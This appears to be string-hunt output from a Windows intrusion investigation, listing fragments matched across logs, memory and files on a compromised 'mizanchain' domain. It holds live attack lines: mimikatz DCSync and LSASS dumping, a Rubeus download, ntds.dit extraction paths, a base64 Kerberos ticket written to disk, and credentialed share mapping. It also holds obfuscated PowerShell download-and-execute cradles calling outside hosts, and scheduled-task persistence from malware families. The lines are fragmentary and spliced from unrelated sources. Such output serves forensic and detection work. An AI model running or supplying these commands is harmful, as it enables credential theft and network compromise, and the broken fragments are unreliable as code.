+      1  Principal Name=adm.r.cruz@mizanchain.com
+      1 powershell -NoProfile -ep Bypass -c " $response = Invoke-WebRequest -Urih
+      1 powershell -nop -exec bypass -c "IEX (New-Object Net.WebClient).DownloadString(Bypass UACIniciar{
+      1 powershell Invoke-WebRequest 
+      1 \\.\pipe\kiwi\mimikatz
+      1 Pelsakey get-remotemachineaccounthash get-remotenlkmkey get-rickastley get-servicefilepermission get-servicepermission get-serviceunquoted get-sitelistpassword get-system  get-timedscreenshot get-unattendedinstallfile get-unconstrained get-usbkeystrokes get-vaultcredential get-vulnautorun get-vulnschtask grant-adidnspermission gupt-backdoor invoke-aclscanner invoke-adrecon invoke-adsbackdoor invok
+      1 ParameterBinding(Join-Path): name="ChildPath"; value="Bootstrap-2026.12.06T23.10.02.4359911Z.log"
+      1 ParameterBinding(Invoke-WebRequest): name="Uri"; value="http://10.10.1.20/uploads/kyc/CUS-777777/Rubeus.exe"
+      1 ParameterBinding(Invoke-WebRequest): name
+      1 ParameterBinding(Invoke-WebRequest): n
+      1 \Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86Key
+      1 \Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64dllSdbs
+      1 \Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64fs
+      1 \Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump
+      1 (oslocationnameComputerNameCSDVersionProductName" /sc minute /mo 5 /tr """ && schtasks /run /tn "schtasks /delete /tn "Local\$myprogram$
+      1  Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='OriginalFileName'>MpCmdRun.exe</Data><Data Name='CommandLine'>"C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26100.4-0\MpCmdRun.exe" GetDeviceTicket -AccessKey E7D99112-5E14-FDD9-3EFD-B02DFDA6739F </Data><Data Name='CurrentDirectory'>C:\Windows\system32\</Data><Data Name='User'>NT AUTHORITY\NETWORK SERVI
+      1 onId, ThreadCount, WorkingSetSize, KernelModeTime, UserModeTime, ParentProcessId FROM Win32_Process
+      1 \OneDriveUpdateCore.exe\warAndDolphins.docxschtasks.exe /create /TN OneDriveStandal0ne /SC minute /mo 6 /tr
+      1 objshell.run """%s""", 0, falseschtasks /create /tn "
+      1 _obfuscate_deobfuscate\certutil.exe
+      1 ntdsutil.exentdsutil couldn't verify the passwordntds database filesntds working directory pathcould not open dit database
+      1 \ntdsutil.exe ntdscr fu
+      1 ntdsutilactivate instance ntdscreate full
+      1 \ntds\ntds.dit\config\sam\config\security\config\system
+      1 \ntds\ntds.dit
+      1 nsoft\Windows Defender\Reporting\Notification\55b137c769797562ea97d7fb5c2d862e\8a4cb605b39e0bd5082450b32a910250
+      1 -nomimikatz-pedokremez-plocklist-killrdp-greetings-norename-append=-multiproc--samba--full--fast=
+      1 Njrat 0.7www.upload.eeschtasks /create /sc minute /mo 1 /tn Server /tr [ScrollLock]
+      1 Njrat 0.7 GoldenSelect * From AntiVirusProductwww.upload.ee/image/2298158/koli.swfReverseMouseschtasks /create /sc minute /mo 1 /tn Server /tr
+      1 nitoring\Agent\procdump\x86"
+      1 ng(Measure-Object): name="InputObject"; value="\\ca01\root\cimv2:Win32_Processor.DeviceID="CPU0""
+      1 New-Service
+      1 (New-Object System.Net.WebClient).DownloadFile([System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64StringStart-Process -FilePath rundll32.exe -ArgumentList "$env:TEMP\$<FILE_TO_DOWNLOAD>$,rundll32EntryPoint"
+      1 net.tcp://{0}:23566/IModuleGetter%USERPROFILE%\AppData\Local\Temp\NetPlatform/C schtasks /create /tn \Defaults\
+      1 ne=auditpol /get /subcategory:"Certification Services" | Select-String "Cert"; "AuditFilter: " + ((certutil -getreg CA\AuditFilter | Select-String "AuditFilter") -join " "); "CertSvc: " + (Get-Service CertSvc).Status; "4886/4887 local 7d: " + (Get-WinEvent -FilterHashtable @{LogName="Security";Id=4886,4887;StartTime=(Get-Date).AddDays(-7)} -ErrorAction SilentlyContinue | Measure-Object).Count
+      1 ndtpro.xyz/njpowershell -command IEX(New-Object Net.Webclient).DownloadString(ping 127.0.0.1 && del
+      1 Namespace = ROOT\CIMV2; NotificationQuery = SELECT * FROM Win32_ProcessStartTrace WHERE ProcessName = 'wsmprovhost.exe'; UserName = NT AUTHORITY\SYSTEM; ClientProcessID = 1084, ClientMachine = ca01; PossibleCause = Temporary
+      1 MyApplication.app,version="1.0.0.0"C:\Temp\Rubeus.exe
+      1 MSTSCDLLSideLoadingSelect * From Win32_Process Where ProcessID =SELECT CommandLine FROM Win32_Process WHERE ProcessId =
+      1 MpCmdRun: Command Line: "C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26100.4-0\MpCmdRun.exe" GetDeviceTicket -AccessKey E7D99112-5E14-FDD9-3EFD-B02DFDA6739F 
+      1 <mk.exeP
+      1 <mk.exep
+      1 <mk.exeH
+      1 MIZANsvc_settleweb01
+      1 MIZANadm.r.cruzweb01
+      1 mizan\adm.r.cruz
+      1 MiniDumpWriteDump took:
+      1 MiniDumpWriteDump read memory failures: %u.
+      1 MiniDumpWriteDump I/O counters:
+      1 MiniDumpToMemSharp
+      1 MiniDumpTest1.exe
+      1 MiniDumpTest1
+      1 MiniDumpStarted
+      1 MiniDumpProvideDump
+      1 MiniDumpCreateLiveAllocationProvider
+      1 MiniDumpCompletedWithSuccess
+      1 MiniDumpCompletedWithFailure
+      1 mimikatz-x64.zip
+      1 mimikatz(powershell) # %slsass memory
+      1 mimikatz #mimikatz 
+      1 mimikatz for windowskiwi flavorbuild with love for poc only
+      1 mimikatz_dolocal
+      1 mimikatz(commandline)mimikatz_doLocal[experimental] patch Events service to avoid new events[masterkey] with password: %s (%s user)KiwiAndRegistryTools
+      1 mimi.exestderr.pl/mimi/mimikatz.exe
+      1 Microsoft.Windows.CertSrv.CertUtil,processorArchitecture="amd64",type="win32",version="5.1.0.0"C:\Windows\system32\certutil.exe
+      1 Microsoft.Cyber.TacticalDetection(New-Object Net.WebClient).DownloadString(-nop -exec bypass -c-WindowStyle hidden
+      1 MI9911~1.CATtiv
+      1 MI9911~1.CAT
+      1 MemoryStreamDownloadString
+      1 mbr overwritten, victim rebooted.schtasks /create /sc minute /mo 1 /tnwhyyoureverseme
+      1 LTreasury    Disk  Y:                
+      1 lprocdump/.claude/shell-snapshots/
+      1 local\ransomdoneflagschtasks /create /f /sc onlogon /tn "windowssecurityhealth" /tr "\"schtasks /delete /f /tn "windowssecurityhealth"
+      1 .LoadXml(System.Text.Encoding.UTF8.GetString(System.Convert.FromBase64String(Request[
+      1 l Name=adm.r.cruz@corp.mizanchain.com
+      1 Line=("ARTEX-ESC1-PKINIT-FROM-CA01 " + (Get-Dat
+      1 \;LanmanRedirector\;Y:00000000000003e7\10.10.1.15\Treasury
+      1 kVolume3\Temp\mk.exe
+      1 klock de mimikatz pour Windows
+      1 kiwi\mimikatzinjecte une librairire communicante dans un processus
+      1 kiwi\mimikatz
+      1 KernelIntegrity state - failed to read the registry key of MiniDump status
+      1 kelloworld de mimikatz pour Windows
+      1 kappfree de mimikatz pour Windows (anti AppLocker)
+      1 Job object info. Job object analysed: "Job object of ME", Info: " TotalUserTime: 10250000, TotalKernelTime: 3093750, ThisPeriodTotalUserTime: 10250000, ThisPeriodTotalKernelTime: 3093750, TotalProcesses: 2, ActiveProcesses: 2, PeakProcessMemoryUsed:11325440, PeakJobMemoryUsed: 12464128, RateControlEnabled: 1"
+      1 isMizanVPNUser
+      1 iroto.tiolertio.cerswregsvr32.exe -sschtasks.exe
+      1 [IO.File]::WriteAllBytes('C:\Temp\adm.kirbi',[Convert]::FromBase64String('doIG0DCCBsygAwIBBaEDAgEWooIFvjCCBbphggW2MIIFsqADAgEFoRUbE0NPUlAuTUlaQU5DSEFJTi5DT02iKDAmoAMCAQKhHzAdGwZrcmJ0Z3QbE2NvcnAubWl6YW5jaGFpbi5jb22jggVoMIIFZKADAgESoQMCAQKiggVWBIIFUtny4M7ZD3PZCtd6rmUKAMQ92shwW2a+xFKdCskeenOOU8oKJ8zphjEIZc9aNLKGdQs1NvHmCeBMz0WGdnpopTe/OzDsmeO045mjI3Y5PVkG8x0j6PhpIQm4DcQ+WFkGgc3hbr8l6nXUYWlG/duNiVOx1A
+      1 Invoke-WmiMethod -Class Win32_Process -Name Create "cmd
+      1 			Invoke-WebRequest -Uri $updatedFileURI -Proxy $
+      1 Invoke-WebRequest -Uri $u -OutFile $f
+      1 Initialized query to binary object for table LogAnalyticsHeartbeats from 134410831399112503 to 134410831499999999 with size limit of 4194304 bytes
+      1 Initialized empty query to binary object for table c2929555819274217181_8312745125093234820 from 134410734539911965 to 134410734599999999 with size limit of 4194304 bytes
+      1 Initialized empty query to binary object for table c2929555819274217181_8312745125093234820 from 134410677198899118 to 134410677199999999 with size limit of 4194304 bytes
+      1 Initialized empty query to binary object for table c2929555819274217181_6969217344149785534 from 134410599118859906 to 134410599199999999 with size limit of 4194304 bytes
+      1 /info6.ps1')}else{iex(new-object net.webclient).downloadstring('\y1.bat && schtasks /create /ru system /sc daily /tn yastcat 'scm event filter')))) {iex(new-object net.webclient).downloadstringJABzAHQAaQBtAGUAPQBbAEUAbgB2AGkAcgBvAG4AbQBlAG4AdABdADoAOgBUAGkAYwBrAEMAbwB1AG4
+      1 Importing cmdlet 'New-Service'.
+      1 If wmi.ExecQuery("SELECT * FROM Win32_Process WHERE Name='"
+      1 if([intptr]::size -eq 4){$b='powershell.exe'}else{$b=$env:windir+'\syswow64\windowspowershell\v1.0\powershell.exe'};$s=new-object system.diagnostics.processstartinfo;$s.filename=$b;$s.arguments='-nop -w hidden -c New-Object IO.MemoryStream(,[Convert]::FromBase64String(''H4sIA,[io.compression.compressionmode]::decompress))).readtoend()';$s.useshellexecute=$false;$s.redirectstandardoutput=$true;$s.w
+      1 IEX (New-Object Net.WebClient).DownloadString('http.jpg'); hackbacktrack
+      1 ice_types.secrets.mimikatz.mimikatzresult
+      1 https://playerenterprises.org/documental/uploads/a9c4af734a682c3eba6f93abd4f8c039.txt/c schtasks /create /sc hourly /mo 1 /tn "{0}" /tr "\"{1}\" \"containimplementation\""delegateinterface.bat
+      1 https://onedrive.live.com/download?cid=8979911B80A8DCD
+      1 http://soft.fileshipoo.com/ford/submit_ticket.phpschtasks /create /F  /sc minute /mo 1 /tn "InetlMeFWSreviceManger Folder.exeFolder\Folder.exe
+      1 http://blog.gentilkiwi.com/mimikatzsearchpasswordsmod_cryptong::getprivatekey/privatekeyblobtopvk :dump des sessions courantes par providers lsasskiwiandregistrytools
+      1 HSettlements                       
+      1 HKLM\SOFTWARE&root\cimv2:SELECT * FROM Win32_Process
+      1 HKLM\SOFTWARE\Microsoft\Windows Defender\Reporting\Notification\de446bbf7b2e7fe9a38f9c5fbcc86eaf\9a632cbbf8facefe9911bdbd44fd4413
+      1 HKLM\SOFTWARE\Microsoft\Windows Defender\Reporting\Notification\55b137c769797562ea97d7fb5c2d862e\8a4cb605b39e0bd5082450b32a910250
+      1 HKEY_LOCAL_MACHINE\HARDWARE\DESCRIPTION\SYSTEM\CENTRALPROCESSOR\0[InternetShortcut]{0}URL={1}{0}schtasks /create /sc minute /moSELECT * FROM FirewallProduct
+      1 HDecemberSettlements-2026          
+      1 ='hBjnKTqfXoEiIHyUmSwQbFutPveORzdYJAcsaxpDWVGLCrNMglZk';$=[System.Convert]::FromBase64String([System.IO.File]::ReadAllText($));remove-item $;for($i=0;$i -lt $.count;){for($j=0;$j -lt $.length;$j++){$[$i]=$[$i] -bxor $[$j];$i++;if($i -ge $.count){$j=$.length}}};$=[System.Text.Encoding]::UTF8.GetString($);iex $-command "
+      1 hain.com\svc_settle <REDACTED-SMB-PASSWORD>
+      1 H*\\10.10.1.15\Treasury
+      1 gxURiXjATc:\Users\Mahmoud Kaibdaki\Desktop\https://pastebin.comFromBase64Stringget_ExecutablePathFileSplit
+      1 github.com/rclone/rclone
+      1 gitclonehttps://github.com/gentilkiwi/mimikatzhttps://github.com/returnvar/wcehttps://github.com/mbrg/power-pwnhttps://github.com/secureauthcorp/impackethttps://github.com/limerboy/adamantium-thiefhttps://github.com/processus-thief/hekatombhttps://github.com/thewover/donuthttps://github.com/xzb-1248/sparkhttps://github.com/n1nj4sec/pupyhttps://github.com/byt3bl33d3r/offensivenimhttps://github.com/
+      1 ghttp://138.124.186.237/verify.phpSELECT * FROM Win32_Process
+      1 .getstring($convert::frombase64string;&(bitsadmin.exe /transfer join($env:temp
+      1 function Invoke-WebRequestWithRootCaVerification
+      1 from Win32_Process
+      1 from MSFT_NetNeighborfrom Win32_NetworkLoginProfilefrom Win32_IP4RouteTablefrom Win32_DCOMApplicationfrom Win32_SystemDriverfrom Win32_Sharefrom Win32_Process
+      1 ::FromBase64String('Yzpc
+      1 ::FromBase64String("Yzpc
+      1 ::FromBase64String('Y21k
+      1 ::FromBase64String("Y21k
+      1 ::FromBase64String('UEs
+      1 ::FromBase64String("UEs
+      1 ::FromBase64String('TVq
+      1 ::FromBase64String("TVq
+      1 ::FromBase64String('SUVY
+      1 ::FromBase64String("SUVY
+      1 ::FromBase64String('SQBuAH
+      1 ::FromBase64String("SQBuAH
+      1 ::FromBase64String('SQBFAF
+      1 ::FromBase64String("SQBFAF
+      1 ::FromBase64String('R2V0
+      1 ::FromBase64String("R2V0
+      1 ::FromBase64String('Qzpc
+      1 ::FromBase64String("Qzpc
+      1 ::FromBase64String('PAA
+      1 ::FromBase64String("PAA
+      1 ::FromBase64String('JAB
+      1 ::FromBase64String("JAB
+      1 ::FromBase64String('IAB
+      1 ::FromBase64String("IAB
+      1 ::FromBase64String('H4sIA
+      1 ::FromBase64String("H4sIA
+      1 ::FromBase64String('H4s
+      1 ::FromBase64String("H4s
+      1 ::FromBase64String('dXNpbm
+      1 ::FromBase64String("dXNpbm
+      1 ::FromBase64String('dmFy
+      1 ::FromBase64String("dmFy
+      1 ::FromBase64String('dgBhA
+      1 ::FromBase64String("dgBhA
+      1 ::FromBase64String('cwBhA
+      1 ::FromBase64String("cwBhA
+      1 ::FromBase64String('aWV4
+      1 ::FromBase64String("aWV4
+      1 ::FromBase64String('aQBlA
+      1 ::FromBase64String("aQBlA
+      1 ::FromBase64String(
+      1 flush-c2.onrender.comschtasks /create /f /sc onlogon /rl limited /tn onedrivesynccore /tr "onedrivesynchost.execmd.exe /c ping 127.0.0.1 -n 3 > nul & del /f /q "
+      1 FileName:C:\Temp\Rubeus.exe
+      1 FileName:C:\Temp\mk.exe
+      1 {f102501f-1505-46a2-af40-9dbecceca0cf}
+      1 {f102501f-1505-46a2-af40-9dbecceca0c
+      1 e Y: \\10.10.1.15\Treasury /user:corp.mizanchain.com\svc_settle <REDACTED-SMB-PASSWORD>
+      1 executing mimikatz
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-WMI-Activity' Guid='{1418ef04-b0b4-4623-bf7e-d74ab47bbdaa}'/><EventID>5860</EventID><Version>0</Version><Level>0</Level><Task>0</Task><Opcode>0</Opcode><Keywords>0x4000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T01:48:37.9886574Z'/><EventRecordID>1733</EventRecordID><Correl
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>17</EventID><Version>1</Version><Level>4</Level><Task>17</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:55:52.3553403Z'/><EventRecordID>49911</EventRecordID><Correlation/
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>5379</EventID><Version>0</Version><Level>0</Level><Task>13824</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:17:36.1335498Z'/><EventRecordID>289911</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>5152</EventID><Version>1</Version><Level>0</Level><Task>12809</Task><Opcode>0</Opcode><Keywords>0x8010000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:57:49.1899110Z'/><EventRecordID>294223</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>5152</EventID><Version>1</Version><Level>0</Level><Task>12809</Task><Opcode>0</Opcode><Keywords>0x8010000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:48:26.1799113Z'/><EventRecordID>293260</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>5152</EventID><Version>1</Version><Level>0</Level><Task>12809</Task><Opcode>0</Opcode><Keywords>0x8010000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:47:46.4947871Z'/><EventRecordID>293185</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>4688</EventID><Version>2</Version><Level>0</Level><Task>13312</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:47:46.0627048Z'/><EventRecordID>293164</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-PowerShell' Guid='{a0c1853b-5c40-4b15-8766-3cf1c58f985a}'/><EventID>4103</EventID><Version>1</Version><Level>4</Level><Task>106</Task><Opcode>20</Opcode><Keywords>0x0</Keywords><TimeCreated SystemTime='2026-12-07T03:55:56.2858112Z'/><EventRecordID>214899</EventRecordID><Correlation Activi
+      1 error mimikatz_dolocal ; "%s" command of "%s" module not founmimikatz(commandline) # %sgentilkiwi
+      1 ERROR mimikatz_
+      1 ERROR kuhl_m_sekurlsa_pth ; ntlm hash/rc4 key length must be 32 (16 bytes)
+      1 ERROR kuhl_m_sekurlsa_pth ; Get
+      1 ERROR kuhl_m_sekurlsa_acquireLSA ; Key import
+      1 ERROR kuhl_m_sekurlsa_acquireLSA ; Key i
+      1 er::ExecQuery - CIMWin32 : select __RELPATH, ProcessId, CreationDate, UserModeTime, KernelModeTime from Win32_Process
+      1 --enable-easy-off-store-extension-install --load-extensionschtasks /create /tn "securehost" /tr
+      1 eMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86"
+      1 Edward__Security=== INSTALLED HOTFIXES ===    - {0} (Mask: {1})SELECT ProcessId, Name, SessionId, WorkingSetSize FROM Win32_Process
+      1 e:\d:\\ntds.dit.7z
+      1 echo bitsadmin /complete %s ^> nul >> "%s\x.bat"
+      1 echo bitsadmin
+      1 ea6e1609-01b5-52b4-85ae-3169911ad302
+      1 e97f269c927989911f4522f190de711763e86c3d4c0403eeda2c2f82e99cb026.cat
+      1 e97f269c927989911f4522f190de711763e86c3d4c0403eeda2c2f82e99cb026
+      1 Dupn=adm.r.cruz@corp.mizan
+      1 dows\cfmon.batSoftware\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exeschtasks.exe /create /tn Timer /tr %systemroot%/lsmsrc.exe /sc onstart /ru SYSTEMroot\CIMV2SELECT * FROM Win32_PerfFormattedData_PerfProc_Processtaskkill /f /fi 
+      1 "DownloadString""('ht'+'tps://bit.ly/3z5jpYq')"
+      1 DownloadStringAsync
+      1 \Device\HarddiskVolume3\Windows\System32\certutil.exe::$EA
+      1 \Device\HarddiskVolume3\Windows\PSEXESVC.exe
+      1 	Destination Port:		59911
+      1 dendimirror botnetschtasks /create /tn azuresdkservice
+      1 &{DBFE9911-9005-42B9-A05E-72F0FB987165}
+      1 &{DBE9911E-C979-4B5C-847E-1772D79AF20A}
+      1 \data\adamntds.dit
+      1 CymulateScreenShotTrojan.pdbbitsadmin.exe /transfer "cymulate_%attack_id%" %stager_link% "%programdata_path%\%file_to_download%iex ((new-object net.webclient).downloadstring
+      1 C:\WINDOWS\SYSTEM32\schtasks.exe
+      1 c:\windows\system32\comsvcs.dll
+      1 c:\windows\NTDS\ntds.dit
+      1 "C:\Temp\mk.exe" privilege::debug "lsadump::dcsync /domain:corp.mizanchai
+      1 /c start "" "%s" "%s",ssostringbundle "%s"/c start "" "%s" "%s",microsoft_vc80_crt_manifest "%s"%sonedrivewidgethost_26.198.%s.%s_26.199.%s.%s.exebitsadmin.exe" /transfer myjob_%u /download /pr
+      1 /c start /min bitsadmin /transfer amijob /download /priority high %s "%s"
+      1 /c start /b schtasks
